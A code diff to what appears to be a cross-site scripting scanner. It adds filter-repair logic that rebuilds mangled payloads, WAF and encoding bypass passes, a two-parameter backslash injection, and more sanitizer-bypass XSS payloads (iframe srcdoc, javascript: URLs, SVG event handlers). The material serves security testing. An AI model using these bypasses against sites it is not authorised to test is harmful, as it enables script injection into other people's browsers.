@@ -3,6 +3,7 @@ from __future__ import annotations
 import hashlib
 import html as html_mod
 import concurrent.futures as cf
+import difflib
 import itertools
 import re
 import sys
@@ -11,7 +12,8 @@ import time
 from urllib.parse import parse_qsl, quote, unquote, urljoin, urlsplit
 
 from . import crlf as crlf_mod
-from . import adapt, detect, domtaint, harvest, params, payloads, refine, runlog, waf
+from . import (adapt, detect, domtaint, harvest, mutate, params, payloads, refine,
+               runlog, transport, waf)
 
 DOM_HASH_SOURCES = ("location.hash", "location.href", "document.url",
                     "document.documenturi")
@@ -69,6 +71,8 @@ ALL_PAYLOAD_CONTEXTS = ("html", "attribute", "attribute_unquoted", "script",
 
 PARAM_BUDGET = None
 DEFAULT_PARAM_BUDGET = 600
+SILENT_BUDGET = 160
+TRANSPORT_MAX = 8
 WAF_STREAK = 20
 WAF_STREAK_HOT = 6
 WAF_HOT_AFTER = 2
@@ -129,7 +133,7 @@ def _payload_stream(contexts, payloads_list, char_map, evade, recall, broaden):
 def _probe_payloads(client, send, payloads_list, contexts, char_map, evade,
                     recall=False, broaden=False, prefix="", require_tag=False,
                     keep=None, budget=None, stats=None, base_code=None, host=None,
-                    canary=None, scout_ok=True):
+                    canary=None, scout_ok=True, skip=None, tried_out=None):
     main_work = []
     scout_work = []
     main_tried = set()
@@ -236,6 +240,10 @@ def _probe_payloads(client, send, payloads_list, contexts, char_map, evade,
             main_tried.add((ctx, p))
             if keep is not None and not keep(p, ctx):
                 continue
+            if skip is not None and p in skip:
+                continue
+            if tried_out is not None:
+                tried_out.add(p)
             if p in cache:
                 pr = cache[p]
                 if p in scouted:
@@ -555,6 +563,8 @@ def _probe_reflection(send, mk, recall=False, allow_shape=True, orig_blocked=Non
             cmap = detect.char_survival(body, mk, window=win, ci=True)
             status = base.status_code
         return {"mode": "normal", "refs": refs, "base_code": base_code,
+                "ctfull": (presp if presp is not None else base).headers.get(
+                    "Content-Type", ""),
                 "ctype": _ctype(presp if presp is not None else base),
                 "char_map": cmap, "marker": mk, "prefix": prefix,
                 "status": status, "body": body,
@@ -660,6 +670,7 @@ def _build_finding(pr, method, url, param, mk, payloads_list, send, client, evad
                 return True
             return detect.breaks_survive(p, _cm)
     if pr["refs"]:
+        tried = set()
         working, blocked = _probe_payloads(client, send, payloads_list, pr["contexts"],
                                            pr["char_map"], evade_eff, recall,
                                            broaden=broaden,
@@ -672,7 +683,21 @@ def _build_finding(pr, method, url, param, mk, payloads_list, send, client, evad
                                            scout_ok=(method == "GET"),
                                            budget=(PARAM_BUDGET if PARAM_BUDGET is not None
                                                    else (RECALL_PARAM_BUDGET if recall
-                                                         else DEFAULT_PARAM_BUDGET)))
+                                                         else DEFAULT_PARAM_BUDGET)),
+                                           tried_out=tried)
+        if not working and broaden and not evade_eff and not blocked \
+                and not pstats.get("budget_exhausted") and SILENT_BUDGET:
+            more, blocked2 = _probe_payloads(client, send, payloads_list, pr["contexts"],
+                                             pr["char_map"], True, False,
+                                             broaden=False, prefix=pr.get("prefix", ""),
+                                             keep=keep, stats={},
+                                             base_code=pr.get("base_code"),
+                                             host=refine.host(url), scout_ok=False,
+                                             budget=SILENT_BUDGET, skip=tried)
+            blocked += blocked2
+            if more:
+                working = more
+                pstats["silent_filter"] = True
     else:
         working, blocked = [], 0
     if pr["mode"] == "normal":
@@ -686,6 +711,9 @@ def _build_finding(pr, method, url, param, mk, payloads_list, send, client, evad
                      pr["status"], pr["body"], pr.get("marker", mk))
         if pstats.get("budget_exhausted"):
             f["budget_exhausted"] = True
+        if pstats.get("silent_filter"):
+            f["note"] = ("suzgec bazi karakterleri ya da sozcukleri sessizce siliyor; "
+                         "donusturulmus yuk silinmeden gecti")
         if pr.get("ctype"):
             f["content_type"] = pr["ctype"]
         if pr.get("split"):
@@ -849,6 +877,214 @@ def _strip_variants(base, gone):
     return out
 
 
+REPAIR_GOALS = {
+    "html": ("<svg onload=alert(1)>", "<img src=x onerror=alert(1)>",
+             "<script>alert(1)</script>", "<iframe src=javascript:alert(1)>"),
+    "attribute": ('"><svg onload=alert(1)>', '" onmouseover=alert(1) x="',
+                  "'><svg onload=alert(1)>", "' onmouseover=alert(1) x='"),
+    "attribute_unquoted": ("><svg onload=alert(1)>", " onmouseover=alert(1) "),
+    "script": ("</script><svg onload=alert(1)>", "${alert(1)}", "';alert(1)//",
+               '";alert(1)//'),
+    "uri": ("javascript:alert(1)",),
+    "comment": ("--><svg onload=alert(1)>",),
+}
+REPAIR_MAX = 40
+REPAIR_BLOCKS = 3
+REPAIR_PER_GOAL = 10
+_CLOSER_HEAD_RE = re.compile(r"</([A-Za-z]+)>")
+_ENC_HINT = ("&lt;", "&gt;", "&quot;", "&#", "&amp;", "\\u00", "\\x", "%3c", "%3e", "%22")
+
+
+def _echo(body, mk, end, want=None):
+    best = None
+    a = body.find(mk)
+    while a >= 0:
+        b = body.find(end, a + len(mk))
+        if b < 0:
+            break
+        seg = body[a + len(mk):b]
+        if len(seg) < 400:
+            if want is not None and seg == want:
+                return seg
+            low = seg.lower()
+            if best is None or (any(h in best.lower() for h in _ENC_HINT)
+                                and not any(h in low for h in _ENC_HINT)):
+                best = seg
+        a = body.find(mk, a + len(mk))
+    return best
+
+
+def _closer_variants(goal):
+    m = _CLOSER_HEAD_RE.match(goal)
+    if not m:
+        return []
+    n = m.group(1)
+    rest = goal[m.end():]
+    c = "</%s>" % n
+    forms = ["</%s>" % n.upper(), "</%s>" % _flip(n), _nest(c), "</%s >" % n,
+             "</%s\t>" % n, "</%s/x>" % n, "</%s\n>" % n, "</%s x>" % n]
+    return [f + rest for f in forms]
+
+
+def _repair_variants(goal, echo):
+    out = []
+
+    def add(v):
+        if v and v != goal and v not in out:
+            out.append(v)
+
+    sm = difflib.SequenceMatcher(None, goal, echo, autojunk=False)
+    pure = [(i1, i2) for tag, i1, i2, j1, j2 in sm.get_opcodes()
+            if tag == "delete" or (tag == "replace" and j2 - j1 <= 1 and i2 - i1 > 2)]
+
+    def build(fn):
+        v = []
+        last = 0
+        for a, b in pure:
+            v.append(goal[last:a])
+            v.append(fn(goal[a:b]))
+            last = b
+        v.append(goal[last:])
+        return "".join(v)
+
+    if pure:
+        add(build(_nest))
+        add(build(lambda t: _nest(_nest(t))))
+        add(build(mutate._case_mix))
+        if any(goal[a:b].isspace() for a, b in pure):
+            for sep in ("\t", "\n", "\x0c", "/"):
+                add(build(lambda t, _s=sep: _s if t.isspace() else t))
+        for a, b in pure:
+            t = goal[a:b]
+            if t.startswith("<") and t.endswith(">") and not t.startswith("</"):
+                add(goal[:b - 1] + " " + goal[b:])
+                add(goal[:b - 1] + "//" + goal[b:])
+                add(goal[:b - 1] + " x=" + goal[b:])
+    m = _CLOSER_HEAD_RE.match(goal)
+    if m and m.group(0).lower() not in echo.lower():
+        for v in _closer_variants(goal):
+            add(v)
+    return out[:REPAIR_PER_GOAL]
+
+
+def _variant_ok(txt, echo2, v, goal, ctx):
+    if echo2 is None:
+        return False
+    if goal in echo2 and _payload_landed(txt, goal, ctx):
+        return True
+    if v not in echo2:
+        return False
+    m = _CLOSER_HEAD_RE.match(goal)
+    if m:
+        rest = goal[m.end():]
+        return rest in echo2 and bool(re.match(r"(?i)</%s[^A-Za-z0-9>]?[^>]*>" % m.group(1),
+                                               echo2))
+    if ">" not in v[-3:] and v.startswith("<"):
+        return True
+    return _payload_landed(txt, v, ctx)
+
+
+def _repair_mode(send, mk, pr):
+    if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
+        return None
+    end = mk[::-1]
+    ctxs = []
+    for c in (pr.get("contexts") or []) or ["html"]:
+        c = "html" if c in ("encoded", "none", "json_reflection") else c
+        if c not in ctxs:
+            ctxs.append(c)
+    ctxs = ctxs[:3]
+    plan = []
+    for ctx in ctxs:
+        goals = list(REPAIR_GOALS.get(ctx, ()))
+        if ctx in ("rcdata", "style"):
+            name = detect.enclosing_element(pr.get("body") or "", pr.get("marker") or mk)
+            if name:
+                goals = ["</%s><svg onload=alert(1)>" % name,
+                         "</%s><img src=x onerror=alert(1)>" % name]
+        for g in goals:
+            if (ctx, g) not in plan:
+                plan.append((ctx, g))
+    working = []
+    notes = []
+    blocks = 0
+    sent = 0
+    last = None
+    for ctx, goal in plan:
+        if sent >= REPAIR_MAX or blocks >= REPAIR_BLOCKS or len(working) >= 2:
+            break
+        sent += 1
+        r = send(mk + goal + end)
+        if r is None:
+            continue
+        if _is_block(r):
+            blocks += 1
+            continue
+        try:
+            body = r.text or ""
+        except Exception:
+            continue
+        echo = _echo(body, mk, end, goal)
+        if echo is None or echo == goal:
+            continue
+        if any(h in echo.lower() for h in _ENC_HINT) and not any(h in goal.lower()
+                                                                 for h in _ENC_HINT):
+            continue
+        for v in _repair_variants(goal, echo):
+            if sent >= REPAIR_MAX or blocks >= REPAIR_BLOCKS:
+                break
+            sent += 1
+            r2 = send(mk + v + end)
+            if r2 is None:
+                continue
+            if _is_block(r2):
+                blocks += 1
+                continue
+            try:
+                txt = r2.text or ""
+            except Exception:
+                continue
+            if _variant_ok(txt, _echo(txt, mk, end, v), v, goal, ctx):
+                working.append(v)
+                notes.append("%s -> %s" % (goal[:40], echo[:40]))
+                last = (r2.status_code, txt, ctx)
+                break
+    if not working:
+        return None
+    return {"working": working, "status": last[0], "body": last[1], "ctx": last[2],
+            "repair": notes}
+
+
+def _pair_mode(client, url, cands):
+    names = [n for n, _ in cands]
+    for a in names:
+        for b in names:
+            if a == b:
+                continue
+            for tail in (";alert(1)//", "-alert(1)//", "+alert(1)//"):
+                target = params.set_param(params.set_param(url, a, "\\"), b, tail)
+                try:
+                    r = client.get(target)
+                except Exception:
+                    r = None
+                if r is None or _is_block(r):
+                    break
+                try:
+                    body = r.text or ""
+                except Exception:
+                    break
+                if detect.payload_lands(body, tail, "script"):
+                    f = _finding("GET", params.set_param(url, a, "\\"), b,
+                                 _synthetic_refs(["script"]), {"\\": True}, [tail],
+                                 r.status_code, body, tail)
+                    f["how"] = "pair-backslash"
+                    f["companion"] = {a: "\\"}
+                    f["note"] = ("iki parametre birlikte: %s sonundaki ters bolu kapanis "
+                                 "tirnagini yutuyor, %s degeri kod olarak calisiyor" % (a, b))
+                    return f
+    return None
+
+
 def _strip_mode(send, mk, pr):
     if pr is None or pr.get("mode") != "normal" or not pr.get("refs"):
         return None
@@ -919,6 +1155,18 @@ SANITIZER_SET = (
     '<math><a xlink:href=javascript:alert(1)>x</a></math>',
     '<svg><a xlink:href=javascript:alert(1)><text x=10 y=20>x</text></a></svg>',
     '<img src=x onerror=alert(1)//',
+    '<iframe srcdoc="<script>alert(1)</script>"></iframe>',
+    '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>',
+    '<iframe srcdoc="<img src=x onerror=alert(1)>"></iframe>',
+    '<object data=javascript:alert(1)></object>',
+    '<embed src=javascript:alert(1)>',
+    '<form><button formaction=javascript:alert(1)>x</button></form>',
+    '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+    '<svg><set onbegin=alert(1) attributeName=x to=1>',
+    '<video><source onerror=alert(1)></video>',
+    '<input autofocus onfocus=alert(1)>',
+    '<marquee onstart=alert(1)>x</marquee>',
+    '<a href="data:text/html,<script>alert(1)</script>">x</a>',
 )
 
 
@@ -968,11 +1216,16 @@ def _sanitizer_mode(send, mk, pr):
 
 def _tag_finding(url, param, mk, tm, method="GET"):
     cm = {c: True for c in detect.PROBE_TAIL}
-    f = _finding(method, url, param, _synthetic_refs(["html"]), cm, tm["working"],
-                 tm["status"], tm["body"], tm["working"][0])
+    f = _finding(method, url, param, _synthetic_refs([tm.get("ctx") or "html"]), cm,
+                 tm["working"], tm["status"], tm["body"], tm["working"][0])
     f["how"] = "tag-probe"
     f["probe"] = "tag"
     f["note"] = "duz isaret yansimadi; etiket bicimli girdi yansidi"
+    if tm.get("repair"):
+        f["probe"] = "repair"
+        f["how"] = "filter-repair"
+        f["note"] = ("suzgec yuku degistiriyor (%s); degisiklige gore onarilan yuk "
+                     "calisir halde gecti" % "; ".join(tm["repair"][:3]))
     if tm.get("gone"):
         f["probe"] = "strip"
         f["how"] = "strip-bypass"
@@ -985,6 +1238,63 @@ def _tag_finding(url, param, mk, tm, method="GET"):
     return f
 
 
+def _weak(f):
+    return f is None or not f.get("working_payloads") \
+        or f.get("context") in NON_EXECUTABLE_CONTEXTS
+
+
+def _transport_pass(client, url, name, pr, payloads_list, evade, orig_blocked,
+                    mk_send=None, method="GET", orig=None):
+    if pr is None:
+        return None
+    if orig is None:
+        orig = transport.original(url, name)
+    mode = pr.get("mode")
+    reflected = mode == "normal" and bool(pr.get("refs"))
+    cm = pr.get("char_map") or {}
+    specs = list(transport.value_specs(orig))
+    if (mode == "dead" and pr.get("why") == "yansima-yok") or (mode == "normal"
+                                                                and not pr.get("refs")):
+        specs += transport.keep_specs(orig)
+    if (reflected or (mode == "normal" and pr.get("reachable"))) \
+            and not all(cm.get(c) for c in "<\"'"):
+        specs += transport.char_specs(pr.get("ctfull") or "", pr.get("body") or "")
+    if mode == "waf" or pr.get("waf_split"):
+        specs += transport.pad_specs(post=(method != "GET"))
+    fallback = None
+    for spec in specs[:TRANSPORT_MAX]:
+        mk2 = payloads.marker()
+        if mk_send is not None:
+            tsend = mk_send(spec)
+        else:
+            def tsend(p, _s=spec):
+                try:
+                    return client.get(transport.target(url, name, p, _s))
+                except Exception:
+                    return None
+        pr2 = _probe_reflection(tsend, mk2, False, allow_shape=False,
+                                orig_blocked=orig_blocked)
+        if pr2 is None or pr2.get("mode") == "dead":
+            continue
+        if reflected and spec["k"] in ("url", "wide", "mb"):
+            cm2 = pr2.get("char_map") or {}
+            if not any(cm2.get(c) and not cm.get(c) for c in "<>\"'"):
+                continue
+        f2 = _build_finding(pr2, method, url, name, mk2, payloads_list, tsend, client,
+                            evade, False)
+        if f2 is None:
+            continue
+        f2["transport"] = spec
+        f2["note"] = ((f2.get("note") + "; ") if f2.get("note") else "") + \
+            transport.label(spec)
+        if not _weak(f2):
+            f2["how"] = (f2.get("how") or "raw-injection") + "+" + spec["k"]
+            return f2
+        if fallback is None and spec["k"] in ("b64", "struct", "keep"):
+            fallback = f2
+    return fallback
+
+
 def _field_default(name, values):
     if values and values.get(name):
         return values[name]
@@ -995,6 +1305,7 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
              orig_blocked=None, only=None, blocked_out=None, retry=False, hpp=False):
     findings = []
     blind_sent = []
+    pair_cands = []
     for name in params.injectable(url):
         if only is not None and name not in only:
             continue
@@ -1015,19 +1326,27 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
                 blocked_out.append(name)
         f = _build_finding(pr, "GET", url, name, mk,
                            payloads_list, send, client, evade, recall)
-        if f is not None and f.get("how") == "reflected-context" and not f.get("waf_cutoff"):
-            tm = _strip_mode(send, mk, pr)
+        if f is not None and _weak(f) and not f.get("waf_cutoff"):
+            tm = _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr)
             if tm is not None:
                 f = _tag_finding(url, name, mk, tm)
                 _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
                            "bulgu", f, working=tm["working"])
         if f is None and not recall:
             tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
-                  or _strip_mode(send, mk, pr))
+                  or _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr))
             if tm is not None:
                 f = _tag_finding(url, name, mk, tm)
                 _log_param({"mode": "tag", "status": tm["status"]}, "GET", url, name,
                            "bulgu", f, working=tm["working"])
+        if pr is not None and pr.get("mode") == "normal" and "script" in (
+                pr.get("contexts") or ()) and (pr.get("char_map") or {}).get("\\") \
+                and not (f is not None and f.get("working_payloads")):
+            pair_cands.append((name, pr))
+        if not recall and _weak(f):
+            tf = _transport_pass(client, url, name, pr, payloads_list, evade, orig_blocked)
+            if tf is not None and (f is None or not _weak(tf)):
+                f = tf
         if f is not None:
             findings.append(f)
         elif hpp:
@@ -1054,6 +1373,13 @@ def scan_url(client, url, payloads_list=None, blind=None, evade=False, recall=Fa
                     break
         if blind and send(blind) is not None:
             blind_sent.append({"url": url, "param": name})
+    if len(pair_cands) >= 2 and not recall:
+        f = _pair_mode(client, url, pair_cands[:3])
+        if f is not None:
+            drop = (f["param"],) + tuple(f["companion"])
+            findings = [x for x in findings if x.get("working_payloads")
+                        or x.get("param") not in drop]
+            findings.append(f)
     if not findings and only is None and not recall and NAME_SCAN:
         f = _scan_param_name(client, url, payloads_list, evade, orig_blocked)
         if f is not None:
@@ -1110,15 +1436,15 @@ def scan_form(client, action, fields, payloads_list=None, blind=None, evade=Fals
         pr = _probe_reflection(send, mk, recall)
         f = _build_finding(pr, method, action, name, mk,
                            payloads_list, send, client, evade, recall)
-        if f is not None and f.get("how") == "reflected-context" and not f.get("waf_cutoff"):
-            tm = _strip_mode(send, mk, pr)
+        if f is not None and _weak(f) and not f.get("waf_cutoff"):
+            tm = _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr)
             if tm is not None:
                 f = _tag_finding(action, name, mk, tm, method)
                 _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
                            "bulgu", f, working=tm["working"])
         if f is None and not recall:
             tm = (_tag_mode(send, mk, pr, payloads_list) or _sanitizer_mode(send, mk, pr)
-                  or _strip_mode(send, mk, pr))
+                  or _repair_mode(send, mk, pr) or _strip_mode(send, mk, pr))
             if tm is not None:
                 f = _tag_finding(action, name, mk, tm, method)
                 _log_param({"mode": "tag", "status": tm["status"]}, method, action, name,
